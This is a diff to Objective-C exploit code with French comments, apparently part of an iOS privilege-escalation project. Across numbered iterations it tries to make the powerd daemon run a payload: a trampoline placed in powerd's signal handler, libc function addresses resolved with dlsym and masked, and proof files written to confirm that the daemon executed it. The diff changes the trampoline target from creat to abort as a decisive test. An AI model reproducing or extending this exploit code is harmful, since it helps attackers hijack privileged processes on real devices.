@@ -2015,7 +2015,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S39 (v219): temoin dans le conteneur de l'app (10 qwords) =====
+        // ===== S39 (v220): test decisif, trampoline = abort ===== 
         //
         // v200 a mesure l'appel systeme du fil de powerd :
         //   S37_SYSCALL pc=0x245f091e4 m24=d2803350 m28=d4001001
@@ -2112,6 +2112,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         // l'ecriture dans /private/var/tmp.  Le temoin passe dans le conteneur
         // de l'app (`<conteneur>/D`, 10 qwords) : c'est le chemin que powerd
         // avait su ecrire en v205.
+        //
+        // v220 : test decisif.  Le temoin creat n'a jamais ete cree, pas meme
+        // en v205.  Deux hypotheses : le handler s'execute mais x0 n'est pas
+        // notre chemin (ou l'ecriture est refusee), ou le handler ne s'execute
+        // pas du tout — le PC n'est pas ps_trampact.  abort() tranche : si le
+        // handler s'execute, le processus meurt et launchd le relance.
         // livre (livre=1) sans produire de preuve, alors qu'en v205 le
         // trampoline creat avait bien cree son fichier.  x0 et la charge utile
         // sont donc corrects, et c'est system() — donc posix_spawn — qui
@@ -2180,7 +2186,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *proofPath =
                 [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
             NSString *deliveredPath =
-                [NSHomeDirectory() stringByAppendingPathComponent:@"D"];
+                @"/private/var/tmp/T";
             if (inject) {
                 [[NSFileManager defaultManager] removeItemAtPath:proofPath
                                                           error:nil];
@@ -2435,7 +2441,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     void *ex = dlsym(RTLD_DEFAULT, "_exit");
                     uint64_t exitAddr = ((uint64_t)(uintptr_t)ex) &
                         0x7fffffffffULL;
-                    void *sy = dlsym(RTLD_DEFAULT, "creat");
+                    void *sy = dlsym(RTLD_DEFAULT, "abort");
                     uint64_t systemAddr = ((uint64_t)(uintptr_t)sy) &
                         0x7fffffffffULL;
                     // v205 : plus de lecture de slide.  Les deux slides sont
